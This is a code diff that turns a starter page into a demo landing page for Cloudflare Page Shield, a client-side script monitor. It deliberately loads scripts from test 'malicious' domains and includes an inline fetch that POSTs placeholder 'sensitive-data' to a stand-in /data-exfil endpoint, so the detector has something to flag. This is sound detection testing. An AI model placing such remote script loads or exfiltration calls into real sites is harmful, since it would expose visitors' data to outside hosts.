@@ -1,32 +1,229 @@
-<!doctype html>
-<html lang="en">
-	<head>
-		<meta charset="UTF-8" />
-		<meta name="viewport" content="width=device-width, initial-scale=1.0" />
-		<title>Hello, World!</title>
-	</head>
-	<body>
-		<h1 id="heading"></h1>
-		<p>This page comes from a static asset stored at `public/index.html` as configured in `wrangler.jsonc`.</p>
-		<button id="button" type="button">Fetch a random UUID</button>
-		<output id="random" for="button"></output>
-		<script>
-			fetch('/message')
-				.then((resp) => resp.text())
-				.then((text) => {
-					const h1 = document.getElementById('heading');
-					h1.textContent = text;
-				});
+<!DOCTYPE html>
+<html lang="en" class="dark">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cloudflare Page Shield Demo</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        body {
+            font-family: 'Inter', sans-serif;
+            transition: background-color 0.3s ease, color 0.3s ease;
+        }
+        .feature-card {
+            transition: transform 0.2s ease, box-shadow 0.2s ease;
+        }
+        .feature-card:hover {
+            transform: translateY(-5px);
+        }
+        html.dark .feature-card:hover {
+            box-shadow: 0 10px 15px -3px rgba(243, 128, 32, 0.1), 0 4px 6px -2px rgba(243, 128, 32, 0.05);
+        }
+        html:not(.dark) .feature-card:hover {
+             box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.1), 0 4px 6px -2px rgba(0, 0, 0, 0.05);
+        }
+    </style>
+    <script>
+        tailwind.config = {
+            darkMode: 'class',
+            theme: {
+                extend: {
+                    colors: {
+                        'cf-orange': '#F38020',
+                        'cf-blue': '#00539B',
+                        'dark-bg': '#121212',
+                        'dark-card': '#1E1E1E',
+                    }
+                }
+            }
+        }
+    </script>
+</head>
+<body class="bg-gray-50 dark:bg-dark-bg text-gray-800 dark:text-gray-200 antialiased">
 
-			const button = document.getElementById("button");
-			button.addEventListener("click", () => {
-				fetch('/random')
-					.then((resp) => resp.text())
-					.then((text) => {
-						const random = document.getElementById('random');
-						random.textContent = text;
-					});
-			});
-		</script>
-	</body>
+    <!-- Navbar -->
+    <nav class="sticky top-0 bg-white/70 dark:bg-dark-bg/70 backdrop-blur-md border-b border-gray-200 dark:border-gray-800 z-10">
+        <div class="max-w-6xl mx-auto px-4 sm:px-6 lg:px-8">
+            <div class="flex items-center justify-between h-16">
+                <span class="text-2xl font-bold text-gray-900 dark:text-white">Page Shield Demo</span>
+                <button id="theme-toggle" class="p-2 rounded-md focus:outline-none focus:ring-2 focus:ring-cf-orange text-gray-500 dark:text-gray-400 hover:bg-gray-100 dark:hover:bg-gray-800">
+                    <svg id="theme-icon-light" class="h-6 w-6 hidden" fill="none" viewBox="0 0 24 24" stroke="currentColor"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 3v1m0 16v1m9-9h-1M4 12H3m15.364 6.364l-.707-.707M6.343 6.343l-.707-.707m12.728 0l-.707.707M6.343 17.657l-.707.707M16 12a4 4 0 11-8 0 4 4 0 018 0z"></path></svg>
+                    <svg id="theme-icon-dark" class="h-6 w-6 hidden" fill="none" viewBox="0 0 24 24" stroke="currentColor"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M20.354 15.354A9 9 0 018.646 3.646 9.003 9.003 0 0012 21a9.003 9.003 0 008.354-5.646z"></path></svg>
+                </button>
+            </div>
+        </div>
+    </nav>
+
+    <main class="max-w-6xl mx-auto px-4 sm:px-6 lg:px-8 py-12">
+
+        <!-- Hero Section -->
+        <section id="hero" class="text-center py-16 md:py-24">
+            <h1 class="text-4xl md:text-6xl font-extrabold tracking-tight mb-4 bg-clip-text text-transparent bg-gradient-to-r from-cf-orange to-cf-blue">
+                Gain Unprecedented Visibility Into Client-Side Security
+            </h1>
+            <p class="text-lg md:text-xl text-gray-600 dark:text-gray-400 max-w-3xl mx-auto">
+                In today's web, third-party scripts are essential but also create a significant attack surface. Page Shield gives you the tools to monitor these scripts, detect threats, and protect your users' sensitive data from client-side attacks.
+            </p>
+        </section>
+
+        <!-- Features Section -->
+        <section id="features" class="py-16">
+            <h2 class="text-3xl font-bold text-center mb-12 text-gray-900 dark:text-white">How It Works</h2>
+            <div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-8">
+                <div class="feature-card p-8 bg-white dark:bg-dark-card rounded-xl border border-gray-200 dark:border-gray-800">
+                    <div class="mx-auto flex items-center justify-center h-12 w-12 rounded-full bg-cf-orange/20 mb-6">
+                        <svg class="h-6 w-6 text-cf-orange" fill="none" viewBox="0 0 24 24" stroke="currentColor"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16m-7 6h7"></path></svg>
+                    </div>
+                    <h3 class="font-bold text-xl mb-3 text-center text-gray-900 dark:text-white">Resource Monitoring</h3>
+                    <p class="text-center text-gray-600 dark:text-gray-400">Get a complete inventory of all scripts, connections, and cookies loaded by your website's visitors. This visibility helps you understand your client-side attack surface and identify any unauthorized resources before they become a problem.</p>
+                </div>
+                <div class="feature-card p-8 bg-white dark:bg-dark-card rounded-xl border border-gray-200 dark:border-gray-800">
+                    <div class="mx-auto flex items-center justify-center h-12 w-12 rounded-full bg-cf-orange/20 mb-6">
+                        <svg class="h-6 w-6 text-cf-orange" fill="none" viewBox="0 0 24 24" stroke="currentColor"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12l2 2 4-4m5.618-4.016A11.955 11.955 0 0112 2.944a11.955 11.955 0 01-8.618 3.04A12.02 12.02 0 003 9c0 5.591 3.824 10.29 9 11.622 5.176-1.332 9-6.03 9-11.622 0-1.042-.133-2.052-.382-3.016z"></path></svg>
+                    </div>
+                    <h3 class="font-bold text-xl mb-3 text-center text-gray-900 dark:text-white">Malicious Activity Detection</h3>
+                    <p class="text-center text-gray-600 dark:text-gray-400">Leverage Cloudflare's vast threat intelligence and machine learning to detect malicious activity in real-time. Page Shield identifies threats like Magecart-style data skimming, crypto mining, and malware injection.</p>
+                </div>
+                <div class="feature-card p-8 bg-white dark:bg-dark-card rounded-xl border border-gray-200 dark:border-gray-800">
+                    <div class="mx-auto flex items-center justify-center h-12 w-12 rounded-full bg-cf-orange/20 mb-6">
+                       <svg class="h-6 w-6 text-cf-orange" fill="none" viewBox="0 0 24 24" stroke="currentColor"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 17h5l-1.405-1.405A2.032 2.032 0 0118 14.158V11a6.002 6.002 0 00-4-5.659V5a2 2 0 10-4 0v.341C7.67 6.165 6 8.388 6 11v3.159c0 .538-.214 1.055-.595 1.436L4 17h5m6 0v1a3 3 0 11-6 0v-1m6 0H9"></path></svg>
+                    </div>
+                    <h3 class="font-bold text-xl mb-3 text-center text-gray-900 dark:text-white">Code Change Detection</h3>
+                    <p class="text-center text-gray-600 dark:text-gray-400">Receive immediate alerts when any of your existing scripts change. This helps you catch unauthorized modifications to your client-side dependencies, a common vector for sophisticated supply chain attacks.</p>
+                </div>
+            </div>
+        </section>
+
+        <!-- Benefits & PCI DSS Section -->
+        <section id="benefits" class="py-16">
+             <div class="bg-white dark:bg-dark-card border border-gray-200 dark:border-gray-700 rounded-xl p-8 md:p-12">
+                <div class="text-center">
+                     <h2 class="text-3xl font-bold mb-4 text-gray-900 dark:text-white">Protect Your Business and Your Customers</h2>
+                     <p class="text-lg text-gray-600 dark:text-gray-400 max-w-4xl mx-auto">
+                         By securing your client-side, you protect your brand's reputation, prevent costly data breaches, and build user trust. Page Shield offers a proactive defense against this often-overlooked threat vector.
+                     </p>
+                </div>
+                <div class="mt-12 border-t border-gray-200 dark:border-gray-700 pt-12">
+                    <h3 class="text-2xl font-semibold text-center mb-8 text-gray-900 dark:text-white">Achieve PCI DSS 4.0 Compliance</h3>
+                    <p class="text-center text-gray-600 dark:text-gray-400 max-w-3xl mx-auto">
+                        Page Shield directly addresses key client-side security requirements in the Payment Card Industry Data Security Standard (PCI DSS) v4.0, which are mandatory for merchants starting in March 2025.
+                    </p>
+                    <div class="mt-8 grid grid-cols-1 md:grid-cols-2 gap-8 max-w-4xl mx-auto">
+                        <div class="p-6 bg-gray-50 dark:bg-gray-900 rounded-lg border border-gray-200 dark:border-gray-800">
+                            <p class="font-semibold text-cf-orange text-lg">Requirement 6.4.3</p>
+                            <p class="mt-2 text-gray-600 dark:text-gray-400">Manage all JavaScript loaded on payment pages. Page Shield discovers and inventories all scripts, allowing you to build and enforce policies to ensure only authorized code executes.</p>
+                        </div>
+                        <div class="p-6 bg-gray-50 dark:bg-gray-900 rounded-lg border border-gray-200 dark:border-gray-800">
+                            <p class="font-semibold text-cf-orange text-lg">Requirement 11.6.1</p>
+                            <p class="mt-2 text-gray-600 dark:text-gray-400">Detect and alert on unauthorized changes. Page Shield's code change detection and malicious script alerts provide the necessary mechanisms to assure script integrity on payment pages.</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+    </main>
+
+    <!-- Footer -->
+    <footer class="border-t border-gray-200 dark:border-gray-800 mt-16">
+        <div class="max-w-6xl mx-auto px-4 sm:px-6 lg:px-8 py-8 text-center text-gray-500 dark:text-gray-400">
+            <p>&copy; 2025 Page Shield Demo. This is not an official Cloudflare product page.</p>
+        </div>
+    </footer>
+
+    <!-- ================================================================= -->
+    <!-- DEMO RESOURCES FOR PAGE SHIELD                                    -->
+    <!-- ================================================================= -->
+
+    <!-- 1. External Scripts -->
+    <script 
+        src="https://cdnjs.cloudflare.com/ajax/libs/moment.js/2.29.1/moment.min.js" 
+        xintegrity="sha512-qTXRIMyZIFb8iQcfjXWCO8+M5Tbc38Qi5WzdPOYZHIlZpzBHG3L3by84BBBOiRGiEb7KFKzJgOkagmd4eE74DA==" 
+        crossorigin="anonymous"
+    ></script>
+    <script src="https://cdn.jsdelivr.net/npm/lodash@4.17.21/lodash.min.js"></script>
+    <script 
+        src="https://stackpath.bootstrapcdn.com/bootstrap/4.4.1/js/bootstrap.min.js" 
+        xintegrity="sha384-wfSDF2E50Y2D1uUdj0O3uMBJnjuUD4Ih7YwaYd1iqfktj0Uod8GCExl3Og8ifwB6" 
+        crossorigin="anonymous"
+    ></script>
+    <script src="https://example.com/analytics.js"></script>
+    <!-- Malicious Demo Scripts -->
+    <script src="https://malicious.cf-malicious-test.domain.example.com/1.js"></script>
+    <script src="https://another.malicious.cf-malicious-test.domain.example.com/2.js"></script>
+    <script src="https://threat.malicious.cf-malicious-test.domain.example.com/3.js"></script>
+    <script src="https://cf-malicious-test.url.example.com/500.js"></script>
+    <script src="https://polinaryapp.com/21ecefdd84a1d2a730.js"></script>
+    <script src="https://examples.page-shield.workers.dev/0001.js"></script>
+
+
+    <!-- 2. Internal Scripts -->
+    <script src="/js/internal-1.js"></script>
+    <script src="/js/internal-2.js"></script>
+    <script src="/js/internal-3.js"></script>
+    <script src="/js/internal-4.js"></script>
+    <script src="/js/internal-5.js"></script>
+
+    <!-- 3. Inline Scripts -->
+    <script>
+        // INLINE SCRIPT 1: Theme Toggler and UI Initialization
+        const themeToggleBtn = document.getElementById('theme-toggle');
+        const lightIcon = document.getElementById('theme-icon-light');
+        const darkIcon = document.getElementById('theme-icon-dark');
+        const htmlEl = document.documentElement;
+
+        function setTheme(theme) {
+            if (theme === 'dark') {
+                htmlEl.classList.add('dark');
+                lightIcon.classList.remove('hidden');
+                darkIcon.classList.add('hidden');
+            } else {
+                htmlEl.classList.remove('dark');
+                darkIcon.classList.remove('hidden');
+                lightIcon.classList.add('hidden');
+            }
+        }
+
+        themeToggleBtn.addEventListener('click', () => {
+            const newTheme = htmlEl.classList.contains('dark') ? 'light' : 'dark';
+            setTheme(newTheme);
+            localStorage.setItem('theme', newTheme);
+        });
+
+        const savedTheme = localStorage.getItem('theme') || 'dark';
+        setTheme(savedTheme);
+    </script>
+    <script>
+      // INLINE SCRIPT 2: Set Cookies
+      console.log("Setting 5 demo cookies.");
+      document.cookie = "session_id=12345; path=/; max-age=86400";
+      document.cookie = "user_preference=dark; path=/; max-age=31536000";
+      document.cookie = "tracker_id=xyz-987; path=/";
+      document.cookie = "ab_test_group=B; path=/; max-age=604800";
+      document.cookie = "has_seen_popup=true; path=/";
+    </script>
+    <script>
+      // INLINE SCRIPT 3: Make Connections
+      console.log("Making 5 demo connections.");
+      fetch("https://api.github.com/users/cloudflare").catch(e => console.error("GitHub fetch failed:", e));
+      fetch("https://api.weather.gov/points/39.7456,-97.0892").catch(e => console.error("Weather fetch failed:", e));
+      fetch("https://jsonplaceholder.typicode.com/todos/1").catch(e => console.error("Typicode fetch failed:", e));
+      fetch("https://hookb.in/nP7QwexB8BhZVG2ZLa0Y", { method: 'POST', body: '{"status":"connected"}' }).catch(e => console.error("Hookbin fetch failed:", e));
+      // Malicious demo connection
+      fetch("https://malicious.cf-malicious-test.domain.example.com/data-exfil", { method: 'POST', body: '{"user":"sensitive-data"}' }).catch(e => console.error("Exfil fetch failed:", e));
+    </script>
+    <script>
+      // INLINE SCRIPT 4: Basic configuration object
+      window.AppConfig = { version: '1.0.1', environment: 'demo' };
+      console.log("App config loaded via inline script.");
+    </script>
+    <script>
+      // INLINE SCRIPT 5: A final inline script for logging
+      console.log("All demo resources for Page Shield have been loaded.");
+    </script>
+
+</body>
 </html>
